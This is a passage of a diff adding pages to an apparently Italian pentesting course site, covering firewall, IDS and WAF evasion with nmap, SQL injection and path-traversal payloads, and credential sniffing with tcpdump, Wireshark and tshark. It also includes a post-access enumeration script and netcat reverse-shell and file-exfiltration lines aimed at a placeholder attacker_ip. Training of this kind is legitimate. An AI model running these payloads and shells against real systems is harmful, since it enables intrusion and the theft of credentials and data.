+nmap -PR -sn 192.168.1.0/24   <span class="cm"># ARP ping, solo su LAN</span></code></pre>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('protocols')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Protocolli fondamentali</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('firewalls')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">Firewall, proxy & IDS</div>
+    </div>
+  </div>
+</div>
+
+<!-- FIREWALLS -->
+<div class="page" id="page-firewalls">
+  <h1>Firewall, proxy & IDS/IPS</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 0</span>
+    <span class="tag tag-time">1 settimana</span>
+  </div>
+
+  <p>Prima di capire come aggirarli, devi capire come funzionano. Ogni meccanismo di difesa ha un modello mentale che, una volta compreso, rivela i suoi punti ciechi.</p>
+
+  <h2>Firewall stateless vs stateful</h2>
+  <table>
+    <tr><th>Tipo</th><th>Come funziona</th><th>Punto cieco</th></tr>
+    <tr><td><strong>Stateless</strong></td><td>Filtra ogni pacchetto singolarmente su regole fisse (IP, porta, protocollo). Non ha memoria delle connessioni precedenti.</td><td>Un pacchetto ACK senza precedente SYN passa se la porta è aperta — usabile per bypass e ACK scan</td></tr>
+    <tr><td><strong>Stateful</strong></td><td>Traccia lo stato delle connessioni. Sa che un ACK senza SYN è anomalo.</td><td>Payload malevolo in sessioni legittime (HTTP tunneling, DNS tunneling). Non ispeziona il contenuto applicativo.</td></tr>
+    <tr><td><strong>NGFW</strong></td><td>Inspeziona fino al Layer 7 (DPI - Deep Packet Inspection). Identifica applicazioni indipendentemente dalla porta.</td><td>Traffico cifrato (HTTPS), protocolli che imitano traffico legittimo, bypass via CDN</td></tr>
+  </table>
+
+  <h2>Nmap — rilevare e aggirare i firewall</h2>
+  <div class="code-header"><span>bash — firewall detection e evasion</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># ACK scan: rileva firewall stateful vs stateless
+# Se RST torna → porta non filtrata (stateless o assente)
+# Se niente torna → porta filtrata (stateful blocca)</span>
+nmap -sA target
+
+<span class="cm"># Fragmentation: divide i pacchetti in frammenti piccoli
+# Alcuni firewall non riassemblano prima di filtrare</span>
+nmap -f target             <span class="cm"># frammenta in 8 byte</span>
+nmap --mtu 16 target       <span class="cm"># MTU personalizzato (multiplo di 8)</span>
+
+<span class="cm"># Decoy scan: nasconde il tuo IP tra IP fasulli nei log</span>
+nmap -D RND:10 target                   <span class="cm"># 10 IP random</span>
+nmap -D 1.2.3.4,5.6.7.8,ME target      <span class="cm"># IP specifici + il tuo</span>
+
+<span class="cm"># Source port manipulation
+# Alcuni firewall si fidano di traffico dalla porta 53 o 80</span>
+nmap --source-port 53 target
+nmap --source-port 80 target
+
+<span class="cm"># Timing lento per evitare rate limiting e IDS signature</span>
+nmap -T1 target    <span class="cm"># Sneaky: 15 secondi tra probe</span>
+nmap -T0 target    <span class="cm"># Paranoid: 5 minuti tra probe</span>
+
+<span class="cm"># Idle scan: il tuo IP non appare MAI nei log
+# Usa uno "zombie" host come intermediario
+# Lo zombie deve avere IP ID incrementale prevedibile</span>
+nmap -sI zombie_ip:port target</code></pre>
+
+  <h2>IDS/IPS — come funzionano</h2>
+  <p>Un <strong>IDS</strong> (Intrusion Detection System) rileva e logga traffico anomalo. Un <strong>IPS</strong> (Intrusion Prevention System) lo blocca attivamente. I sistemi più diffusi: Snort, Suricata, Zeek.</p>
+
+  <p>Funzionano in due modi fondamentali:</p>
+  <ul>
+    <li><strong>Signature-based:</strong> confronta il traffico con pattern di attacchi noti. Efficace contro attacchi vecchi, cieco contro zero-day e varianti.</li>
+    <li><strong>Anomaly-based:</strong> apprende il "normale" e allarma su deviazioni. Molti falsi positivi, ma rileva attacchi nuovi.</li>
+  </ul>
+
+  <h2>Tecniche di IDS evasion</h2>
+  <div class="code-header"><span>bash — evasion di IDS/IPS</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># URL encoding: l'IDS cerca "/etc/passwd", tu mandi "%2fetc%2fpasswd"</span>
+curl "http://target/file?name=%2fetc%2fpasswd"
+curl "http://target/file?name=..%2f..%2fetc%2fpasswd"
+
+<span class="cm"># Double encoding: bypassa filtri che decodificano una volta sola</span>
+<span class="cm"># / = %2f = %252f (il % viene prima codificato in %25)</span>
+curl "http://target/file?name=..%252f..%252fetc%252fpasswd"
+
+<span class="cm"># Case variation (su sistemi Windows case-insensitive)</span>
+curl "http://target/Admin/Login"
+curl "http://target/ADMIN/LOGIN"
+curl "http://target/AdMiN/lOgIn"
+
+<span class="cm"># Path traversal con encoding misto</span>
+curl "http://target/file?name=....//....//etc/passwd"
+curl "http://target/file?name=..%c0%af..%c0%afetc/passwd"
+
+<span class="cm"># Traffico lento (low and slow) per evitare soglie di volume</span>
+<span class="cm"># Nmap -T0, o tool come slowloris per HTTP</span></code></pre>
+
+  <h2>WAF — Web Application Firewall</h2>
+  <p>Il WAF è un firewall specializzato per HTTP/S che blocca pattern di attacchi web (SQLi, XSS, RFI, LFI). È il meccanismo di difesa più comune nelle web app moderne.</p>
+
+  <div class="code-header"><span>bash — WAF detection e bypass</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Rilevare la presenza di un WAF</span>
+wafw00f https://target.com    <span class="cm"># identifica il tipo di WAF</span>
+nmap -p 80,443 --script http-waf-detect target
+
+<span class="cm"># Bypass comuni per SQLi</span>
+<span class="cm"># WAF blocca: ' OR 1=1--</span>
+<span class="cm"># Bypass con commenti SQL:</span>
+' /*!OR*/ 1=1--
+' OR/**/ 1=1--
+
+<span class="cm"># Bypass con encoding</span>
+' %4fR 1=1--          <span class="cm"># O in hex</span>
+' ORder by 1--        <span class="cm"># case + parola diversa</span>
+
+<span class="cm"># Bypass con HTTP parameter pollution</span>
+GET /page?id=1&id=2' OR 1=1--   <span class="cm"># alcuni WAF ispezionano solo il primo</span>
+
+<span class="cm"># Identificare regole WAF per reverse engineering</span>
+<span class="cm"># Manda payload uno per uno, vedi quale viene bloccato</span>
+ffuf -u "http://target/search?q=FUZZ" -w payloads.txt -fc 403</code></pre>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('subnetting')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Subnetting & routing</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('wireshark')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">Wireshark & tcpdump</div>
+    </div>
+  </div>
+</div>
+
+<!-- WIRESHARK -->
+<div class="page" id="page-wireshark">
+  <h1>Wireshark & tcpdump</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 0</span>
+    <span class="tag tag-time">1–2 settimane</span>
+  </div>
+
+  <p>Saper leggere una cattura di pacchetti è fondamentale: per capire i propri attacchi, per analizzare il traffico durante un MITM, per debugging di exploit. Wireshark è la GUI, tcpdump è lo strumento da usare su sistemi remoti senza GUI.</p>
+
+  <h2>tcpdump — cattura da terminale</h2>
+  <div class="code-header"><span>bash — tcpdump essenziali</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Base — lista interfacce disponibili</span>
+sudo tcpdump -D
+
+<span class="cm"># Cattura su interfaccia eth0</span>
+sudo tcpdump -i eth0
+
+<span class="cm"># Salva su file (per analisi successiva in Wireshark)</span>
+sudo tcpdump -i eth0 -w capture.pcap
+
+<span class="cm"># Leggi file salvato</span>
+sudo tcpdump -r capture.pcap
+
+<span class="cm"># Opzioni importanti</span>
+-n      <span class="cm"># non risolvere hostname (più veloce, evita DNS leak)</span>
+-nn     <span class="cm"># non risolvere né hostname né porte</span>
+-v      <span class="cm"># verbose (più dettagli header)</span>
+-vv     <span class="cm"># ancora più verbose</span>
+-X      <span class="cm"># mostra payload in hex + ASCII</span>
+-A      <span class="cm"># mostra payload solo ASCII (ottimo per HTTP in chiaro)</span>
+-c 100  <span class="cm"># cattura solo 100 pacchetti poi stop</span>
+-s 0    <span class="cm"># cattura pacchetto intero (default tronca a 262144 byte)</span></code></pre>
+
+  <div class="code-header"><span>bash — tcpdump filtri BPF</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Filtri per host e rete</span>
+sudo tcpdump -i eth0 host 192.168.1.10
+sudo tcpdump -i eth0 src 192.168.1.10        <span class="cm"># solo traffico da questo IP</span>
+sudo tcpdump -i eth0 dst 192.168.1.10        <span class="cm"># solo traffico verso questo IP</span>
+sudo tcpdump -i eth0 net 192.168.1.0/24      <span class="cm"># intera subnet</span>
+
+<span class="cm"># Filtri per porta e protocollo</span>
+sudo tcpdump -i eth0 port 80
+sudo tcpdump -i eth0 dst port 443
+sudo tcpdump -i eth0 portrange 1-1024
+sudo tcpdump -i eth0 tcp
+sudo tcpdump -i eth0 udp
+sudo tcpdump -i eth0 icmp
+
+<span class="cm"># Filtri su flag TCP</span>
+sudo tcpdump -i eth0 'tcp[tcpflags] & tcp-syn != 0'     <span class="cm"># solo SYN</span>
+sudo tcpdump -i eth0 'tcp[tcpflags] & tcp-rst != 0'     <span class="cm"># solo RST</span>
+sudo tcpdump -i eth0 'tcp[tcpflags] == tcp-syn'         <span class="cm"># SOLO SYN (no SYN-ACK)</span>
+
+<span class="cm"># Combinazioni</span>
+sudo tcpdump -i eth0 'host 192.168.1.10 and port 80'
+sudo tcpdump -i eth0 'not port 22'                      <span class="cm"># esclude SSH (te stesso)</span>
+sudo tcpdump -i eth0 -n -A 'port 21 or port 23'        <span class="cm"># FTP e Telnet in chiaro</span>
+
+<span class="cm"># Cattura credenziali HTTP in chiaro</span>
+sudo tcpdump -i eth0 -A -n 'port 80' | grep -iE '(pass|user|login|cookie)'</code></pre>
+
+  <h2>Wireshark — filtri di display</h2>
+  <p>I filtri di Wireshark (display filters) operano sulla cattura già acquisita. Diversi dalla sintassi BPF di tcpdump.</p>
+
+  <div class="code-header"><span>wireshark — filtri display essenziali</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm">## PROTOCOLLI</span>
+http
+dns
+ftp
+smb
+ssh
+tls
+icmp
+arp
+
+<span class="cm">## TCP FLAG</span>
+tcp.flags.syn == 1 && tcp.flags.ack == 0    <span class="cm"># solo SYN (scan in corso?)</span>
+tcp.flags.reset == 1                         <span class="cm"># RST flood?</span>
+tcp.flags == 0x002                           <span class="cm"># solo SYN (hex)</span>
+
+<span class="cm">## HTTP</span>
+http.request.method == "POST"               <span class="cm"># form submission, login</span>
+http.request.uri contains "admin"           <span class="cm"># path interessanti</span>
+http contains "password"                    <span class="cm"># credenziali in chiaro</span>
+http.response.code == 200
+http.response.code >= 400                   <span class="cm"># errori</span>
+
+<span class="cm">## PER IP</span>
+ip.addr == 192.168.1.10                     <span class="cm"># da o verso questo IP</span>
+ip.src == 192.168.1.10
+ip.dst == 192.168.1.10
+ip.addr == 192.168.1.10 && ip.addr == 192.168.1.1   <span class="cm"># conversazione tra due IP</span>
+
+<span class="cm">## SEGUIRE UNA SESSIONE</span>
+tcp.stream eq 5                             <span class="cm"># tutti i pacchetti del TCP stream 5</span>
+
+<span class="cm">## ANOMALIE</span>
+tcp.analysis.retransmission                 <span class="cm"># ritrasmissioni (instabilità?)</span>
+icmp.type == 11                             <span class="cm"># TTL exceeded (traceroute)</span>
+dns.flags.response == 1 && dns.qry.name    <span class="cm"># risposte DNS</span>
+
+<span class="cm">## FTP E CREDENZIALI</span>
+ftp.request.command == "USER"
+ftp.request.command == "PASS"</code></pre>
+
+  <h2>Workflow di analisi MITM</h2>
+  <p>Dopo un ARP spoofing, apri la cattura e segui questo processo:</p>
+
+  <div class="steps">
+    <div class="step">
+      <div class="step-num"></div>
+      <div class="step-content">
+        <h4>Identifica le conversazioni principali</h4>
+        <p>Statistics → Conversations → TCP tab. Ordina per byte trasmessi. Le sessioni più grosse sono le più interessanti.</p>
+      </div>
+    </div>
+    <div class="step">
+      <div class="step-num"></div>
+      <div class="step-content">
+        <h4>Cerca credenziali in chiaro</h4>
+        <p>Filtra <code>ftp || telnet || http.request.method == POST</code>. Usa Edit → Find Packet → String → "password".</p>
+      </div>
+    </div>
+    <div class="step">
+      <div class="step-num"></div>
+      <div class="step-content">
+        <h4>Estrai cookie di sessione</h4>
+        <p>Filtra <code>http</code>, cerca header <code>Cookie:</code>. Click destro → Follow → HTTP Stream per vedere la conversazione completa.</p>
+      </div>
+    </div>
+    <div class="step">
+      <div class="step-num"></div>
+      <div class="step-content">
+        <h4>Esporta oggetti HTTP</h4>
+        <p>File → Export Objects → HTTP. Wireshark riassembla tutti i file trasferiti (immagini, documenti, binari).</p>
+      </div>
+    </div>
+    <div class="step">
+      <div class="step-num"></div>
+      <div class="step-content">
+        <h4>Analizza query DNS</h4>
+        <p>Filtra <code>dns</code>. Vedi cosa sta cercando la vittima, identifica domini interni, server AD, servizi cloud usati.</p>
+      </div>
+    </div>
+  </div>
+
+  <div class="callout tip">
+    <div class="callout-icon">💡</div>
+    <div class="callout-content">
+      <strong>tshark — Wireshark da terminale</strong>
+      tshark usa la stessa sintassi di Wireshark ma funziona da riga di comando. Perfetto per filtrare grandi catture su server remoti.
+    </div>
+  </div>
+
+  <div class="code-header"><span>bash — tshark utile</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Leggi file e applica filtro display</span>
+tshark -r capture.pcap -Y "http.request.method == POST"
+
+<span class="cm"># Estrai campi specifici</span>
+tshark -r capture.pcap -Y "http" -T fields -e ip.src -e http.host -e http.request.uri
+
+<span class="cm"># Credenziali FTP</span>
+tshark -r capture.pcap -Y "ftp.request.command == PASS" -T fields -e ftp.request.arg
+
+<span class="cm"># Statistiche: top IP per pacchetti</span>
+tshark -r capture.pcap -q -z endpoints,ip</code></pre>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('firewalls')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Firewall, proxy & IDS</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('linux')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">Linux offensivo</div>
+    </div>
+  </div>
+</div>
+
+<!-- LINUX -->
+<div class="page" id="page-linux">
+  <h1>Linux offensivo</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 0</span>
+    <span class="tag tag-time">2–3 settimane</span>
+  </div>
+
+  <h2>Filesystem Linux — struttura e permessi</h2>
+  <div class="code-header"><span>bash — permessi e file system</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Lettura permessi</span>
+ls -la /etc/passwd
+<span class="cm"># -rw-r--r-- 1 root root 2743 Jan 1 00:00 /etc/passwd
+# │││││││││
+# │││││││└─ others: r-- (lettura)
+# ││││└──── group:  r-- (lettura)
+# │└─────── owner:  rw- (lettura+scrittura)
+# └──────── tipo: - file, d directory, l symlink</span>
+
+<span class="cm"># Trova file SUID (setuid bit) — vettore di privesc</span>
+find / -perm -4000 -type f 2>/dev/null
+find / -perm -u=s -type f 2>/dev/null
+
+<span class="cm"># Trova file scrivibili da tutti</span>
+find / -writable -type f 2>/dev/null | grep -v proc
+
+<span class="cm"># Trova file scrivibili dal tuo gruppo</span>
+find / -group $(id -gn) -writable 2>/dev/null</code></pre>
+
+  <h2>File critici da conoscere</h2>
+  <table>
+    <tr><th>File</th><th>Contenuto</th><th>Interesse offensivo</th></tr>
+    <tr><td><code>/etc/passwd</code></td><td>Utenti del sistema</td><td>Enumera utenti, shell, home directory</td></tr>
+    <tr><td><code>/etc/shadow</code></td><td>Hash delle password</td><td>Solo root, cracking con hashcat/john</td></tr>
+    <tr><td><code>/etc/crontab</code></td><td>Task pianificati</td><td>Cron job scrivibili → privesc</td></tr>
+    <tr><td><code>/etc/sudoers</code></td><td>Permessi sudo</td><td>sudo misconfiguration → root</td></tr>
+    <tr><td><code>/etc/hosts</code></td><td>DNS locale</td><td>Hostname interni, virtual hosting</td></tr>
+    <tr><td><code>~/.ssh/</code></td><td>Chiavi SSH</td><td>id_rsa → accesso ad altri server</td></tr>
+    <tr><td><code>~/.bash_history</code></td><td>Cronologia comandi</td><td>Password in chiaro nei comandi</td></tr>
+    <tr><td><code>/var/log/</code></td><td>Log di sistema</td><td>Capire cosa gira, chi si è connesso</td></tr>
+    <tr><td><code>/proc/</code></td><td>Info kernel e processi</td><td>/proc/self/environ, /proc/1/cmdline</td></tr>
+  </table>
+
+  <h2>Bash scripting per il pentester</h2>
+  <div class="code-header"><span>bash — script di ricognizione locale</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm">#!/bin/bash
+# Script di enumerazione base post-access</span>
+
+echo <span class="st">"=== SISTEMA ==="</span>
+uname -a
+cat /etc/os-release
+
+echo <span class="st">"=== UTENTE CORRENTE ==="</span>
+id
+whoami
+sudo -l 2>/dev/null     <span class="cm"># cosa posso eseguire con sudo?</span>
+
+echo <span class="st">"=== UTENTI DEL SISTEMA ==="</span>
+cat /etc/passwd | grep -v nologin | grep -v false
+
+echo <span class="st">"=== RETE ==="</span>
+ip addr show
+ip route show
+ss -tlnp 2>/dev/null || netstat -tlnp 2>/dev/null
+
+echo <span class="st">"=== PROCESSI ==="</span>
+ps aux
+
+echo <span class="st">"=== CRON JOBS ==="</span>
+crontab -l 2>/dev/null
+cat /etc/crontab
+ls -la /etc/cron.*
+
+echo <span class="st">"=== SUID BINARIES ==="</span>
+find / -perm -4000 -type f 2>/dev/null
+
+echo <span class="st">"=== PASSWORD IN CHIARO NEI FILE ==="</span>
+grep -r <span class="st">"password"</span> /var/www/ 2>/dev/null
+grep -r <span class="st">"passwd"</span> /etc/ 2>/dev/null | grep -v <span class="st">"#"</span></code></pre>
+
+  <h2>Netcat — il coltellino svizzero</h2>
+  <div class="code-header"><span>bash — netcat essenziale</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Banner grabbing</span>
+nc -nv 192.168.1.10 22
+nc -nv 192.168.1.10 80
+
+<span class="cm"># Port scanning (lento, usa Nmap di preferenza)</span>
+nc -nv -z 192.168.1.10 1-1000
+
+<span class="cm"># Listener: aspetta connessioni in entrata</span>
+nc -lvnp 4444         <span class="cm"># -l listen, -v verbose, -n no DNS, -p porta</span>
+
+<span class="cm"># Reverse shell — sulla vittima:</span>
+nc attacker_ip 4444 -e /bin/bash    <span class="cm"># versione classica (non sempre disponibile)</span>
+
+<span class="cm"># Reverse shell senza -e (bash built-in):</span>
+bash -i >& /dev/tcp/attacker_ip/4444 0>&1
+
+<span class="cm"># Transfer file (dall'attaccante al target)</span>
+<span class="cm"># Attaccante (riceve):</span>
+nc -lvnp 4444 > received_file.txt
+<span class="cm"># Vittima (manda):</span>
+nc attacker_ip 4444 < file_to_send.txt</code></pre>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('wireshark')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Wireshark & tcpdump</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('python')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">Python per il pentester</div>
+    </div>
+  </div>
+</div>
+
+<!-- PYTHON -->
+<div class="page" id="page-python">
+  <h1>Python per il pentester</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 0</span>
+    <span class="tag tag-time">3–4 settimane</span>
+  </div>
+
+  <p>Python è il linguaggio del pentester. Non devi diventare uno sviluppatore — devi saper scrivere script che automatizzano ricognizione, testano vulnerabilità, e manipolano dati di rete.</p>
+
+  <h2>Socket — connessioni a basso livello</h2>
+  <div class="code-header"><span>python — port scanner base</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="kw">import</span> socket
+<span class="kw">import</span> sys
+<span class="kw">from</span> concurrent.futures <span class="kw">import</span> ThreadPoolExecutor
+
+<span class="kw">def</span> <span class="nm">scan_port</span>(host, port, timeout=<span class="fl">1</span>):
+    <span class="kw">try</span>:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        sock.settimeout(timeout)
+        result = sock.connect_ex((host, port))  <span class="cm"># 0 = open</span>
+        sock.close()
+        <span class="kw">return</span> port <span class="kw">if</span> result == <span class="fl">0</span> <span class="kw">else</span> <span class="kw">None</span>
+    <span class="kw">except</span>:
+        <span class="kw">return</span> <span class="kw">None</span>
+
+<span class="kw">def</span> <span class="nm">banner_grab</span>(host, port):
+    <span class="kw">try</span>:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        sock.settimeout(<span class="fl">2</span>)
+        sock.connect((host, port))
+        banner = sock.recv(<span class="fl">1024</span>).decode(<span class="st">'utf-8'</span>, errors=<span class="st">'ignore'</span>).strip()
+        sock.close()
+        <span class="kw">return</span> banner
+    <span class="kw">except</span>:
+        <span class="kw">return</span> <span class="st">""</span>
+
+host = <span class="st">"192.168.56.101"</span>
+ports = range(<span class="fl">1</span>, <span class="fl">1025</span>)
+
+<span class="kw">with</span> ThreadPoolExecutor(max_workers=<span class="fl">100</span>) <span class="kw">as</span> ex:
+    results = list(ex.map(<span class="kw">lambda</span> p: scan_port(host, p), ports))
+
+open_ports = [p <span class="kw">for</span> p <span class="kw">in</span> results <span class="kw">if</span> p]
+<span class="kw">for</span> port <span class="kw">in</span> open_ports:
+    banner = banner_grab(host, port)
+    print(<span class="st">f"[+] {port}/tcp open  {banner[:50]}"</span>)</code></pre>
+
+  <h2>requests — manipolazione HTTP</h2>
+  <div class="code-header"><span>python — fuzzer HTTP base</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="kw">import</span> requests
+<span class="kw">import</span> sys
+
+<span class="kw">def</span> <span class="nm">dir_fuzz</span>(url, wordlist_path):
+    headers = {<span class="st">'User-Agent'</span>: <span class="st">'Mozilla/5.0'</span>}
+    
+    <span class="kw">with</span> open(wordlist_path) <span class="kw">as</span> f:
+        words = f.read().splitlines()
+    
+    <span class="kw">for</span> word <span class="kw">in</span> words:
+        target = <span class="st">f"{url}/{word}"</span>
+        <span class="kw">try</span>:
+            r = requests.get(target, headers=headers, 
+                           allow_redirects=<span class="kw">False</span>, timeout=<span class="fl">5</span>)
+            <span class="kw">if</span> r.status_code <span class="kw">not in</span> [<span class="fl">404</span>, <span class="fl">403</span>]:
+                print(<span class="st">f"[{r.status_code}] {target}  ({len(r.content)} bytes)"</span>)
+        <span class="kw">except</span> requests.exceptions.ConnectionError:
+            <span class="kw">pass</span>
+
+<span class="cm"># Test SQLi base</span>
+<span class="kw">def</span> <span class="nm">test_sqli</span>(url, param):
+    payloads = [<span class="st">"'"</span>, <span class="st">"' OR '1'='1"</span>, <span class="st">"' OR 1=1--"</span>, <span class="st">'"'</span>, <span class="st">"1' AND SLEEP(5)--"</span>]
+    
+    <span class="kw">for</span> payload <span class="kw">in</span> payloads:
+        params = {param: payload}
+        r = requests.get(url, params=params, timeout=<span class="fl">10</span>)
+        <span class="cm"># Cerca errori SQL nella risposta</span>
+        errors = [<span class="st">"sql syntax"</span>, <span class="st">"mysql"</span>, <span class="st">"ORA-"</span>, <span class="st">"syntax error"</span>]
+        <span class="kw">if</span> any(e.lower() <span class="kw">in</span> r.text.lower() <span class="kw">for</span> e <span class="kw">in</span> errors):
+            print(<span class="st">f"[!] Possibile SQLi con payload: {payload}"</span>)
+            print(<span class="st">f"    URL: {r.url}"</span>)</code></pre>
+
+  <h2>Librerie essenziali da imparare</h2>
+  <div class="tool-grid">
+    <div class="tool-card">
+      <div class="tool-name">requests</div>
+      <div class="tool-desc">HTTP client completo. Session, cookie, proxy, autenticazione.</div>
+      <div class="tool-tag">pip install requests</div>
+    </div>
+    <div class="tool-card">
+      <div class="tool-name">scapy</div>
+      <div class="tool-desc">Forgia pacchetti a qualsiasi layer. ARP spoofing, port scan, crafted packets.</div>
+      <div class="tool-tag">pip install scapy</div>
+    </div>
+    <div class="tool-card">
+      <div class="tool-name">paramiko</div>
+      <div class="tool-desc">Client SSH in Python. Automazione di comandi remoti, brute force.</div>
+      <div class="tool-tag">pip install paramiko</div>
+    </div>
+    <div class="tool-card">
+      <div class="tool-name">impacket</div>
+      <div class="tool-desc">Implementazioni Python di protocolli Windows. Essenziale per AD.</div>
+      <div class="tool-tag">pip install impacket</div>
+    </div>
+    <div class="tool-card">
+      <div class="tool-name">pwntools</div>
+      <div class="tool-desc">Framework per exploit development e CTF. Buffer overflow, ROP.</div>
+      <div class="tool-tag">pip install pwntools</div>
+    </div>
+    <div class="tool-card">
+      <div class="tool-name">BeautifulSoup</div>
+      <div class="tool-desc">Parsing HTML per scraping e estrazione di informazioni da pagine web.</div>
+      <div class="tool-tag">pip install bs4</div>
+    </div>
+  </div>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('linux')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Linux offensivo</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('osint')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">OSINT passivo</div>
+    </div>
+  </div>
+</div>
+
+<!-- NMAP PAGE (keeping concise for length) -->
+<div class="page" id="page-nmap">
+  <h1>Nmap in profondità</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 2</span>
+    <span class="tag tag-time">1–2 settimane</span>
+  </div>
+
+  <p>Nmap è il tuo occhio sulla rete. Usarlo davvero significa capire ogni tipo di scan, ogni flag, ogni NSE script. Non "nmap target" — ma il comando giusto per il contesto giusto.</p>
+
+  <h2>Tipi di scan</h2>
+  <div class="code-header"><span>bash — scan types</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># SYN scan (default, richiede root) — stealth, non completa handshake</span>
+sudo nmap -sS target
+
+<span class="cm"># Connect scan (no root) — completa l'handshake, loggato dalle app</span>
+nmap -sT target
+
+<span class="cm"># UDP scan — lento ma fondamentale</span>
+sudo nmap -sU -p 53,67,69,111,123,161,500 target
+
+<span class="cm"># NULL, FIN, XMAS scan — bypass alcuni firewall, non funziona su Windows</span>
+sudo nmap -sN target    <span class="cm"># nessun flag</span>
+sudo nmap -sF target    <span class="cm"># solo FIN</span>
+sudo nmap -sX target    <span class="cm"># FIN+PSH+URG</span>
+
+<span class="cm"># ACK scan — NON trova porte aperte, rileva regole firewall</span>
+sudo nmap -sA target
+
+<span class="cm"># Ping scan — solo host discovery, nessun port scan</span>
+nmap -sn 192.168.1.0/24</code></pre>
+
+  <h2>Scan completo — metodologia standard</h2>
+  <div class="code-header"><span>bash — workflow Nmap standard</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Step 1: host discovery veloce</span>
+sudo nmap -sn 192.168.1.0/24 -oG hosts.txt
+grep "Up" hosts.txt | awk '{print $2}' > live_hosts.txt
+
+<span class="cm"># Step 2: scan porte comuni veloce su tutti gli host vivi</span>
+sudo nmap -sS -T4 --open -iL live_hosts.txt -oG quick.txt
+
+<span class="cm"># Step 3: scan completo su host interessanti</span>
+sudo nmap -sS -sV -sC -O -p- -T4 target -oN full_scan.txt
+
+<span class="cm"># Spiegazione flag:</span>
+<span class="cm"># -sV     → version detection (banner grabbing)</span>
+<span class="cm"># -sC     → default scripts (equivale a --script=default)</span>
+<span class="cm"># -O      → OS fingerprinting</span>
+<span class="cm"># -p-     → tutte le 65535 porte</span>
+<span class="cm"># -T4     → veloce (T0=paranoid, T5=insane)</span>
+<span class="cm"># -oN     → output formato normale (leggibile)</span>
+<span class="cm"># -oX     → output XML (per import in Metasploit, Faraday)</span>
+<span class="cm"># -oG     → output greppable</span>
+<span class="cm"># -oA     → tutti i formati contemporaneamente</span>
+
+<span class="cm"># Step 4: NSE scripts mirati</span>
+nmap -p 445 --script smb-vuln-* target
+nmap -p 80,443 --script http-* target
+nmap -p 21 --script ftp-* target</code></pre>
+
+  <h2>NSE — Nmap Scripting Engine</h2>
+  <p>Gli NSE script sono la vera potenza di Nmap. Categorizzati per funzione:</p>
+  <div class="badge-row">
+    <span class="badge badge-red">vuln</span>
+    <span class="badge badge-amber">exploit</span>
+    <span class="badge badge-blue">discovery</span>
+    <span class="badge badge-green">auth</span>
+    <span class="badge badge-cyan">brute</span>
+    <span class="badge badge-purple">default</span>
+  </div>
+
+  <div class="code-header"><span>bash — NSE scripts utili</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Vulnerability scan generale</span>
+nmap --script vuln target
+
+<span class="cm"># HTTP enumeration</span>
+nmap -p 80,443 --script http-enum,http-methods,http-title target
+nmap -p 80,443 --script http-shellshock target
+
+<span class="cm"># SMB</span>
+nmap -p 445 --script smb-enum-shares,smb-enum-users,smb-security-mode target
+nmap -p 445 --script smb-vuln-ms17-010,smb-vuln-ms08-067 target
+
+<span class="cm"># FTP</span>
+nmap -p 21 --script ftp-anon,ftp-bounce,ftp-vsftpd-backdoor target
+
+<span class="cm"># SSH</span>
+nmap -p 22 --script ssh-auth-methods,ssh2-enum-algos target
+
+<span class="cm"># Database</span>
+nmap -p 3306 --script mysql-info,mysql-enum target
+nmap -p 1433 --script ms-sql-info,ms-sql-config target
+
+<span class="cm"># Cerca tutti gli script disponibili per un servizio</span>
+ls /usr/share/nmap/scripts/ | grep smb</code></pre>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('footprinting')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Footprinting attivo</div>
+    </div>
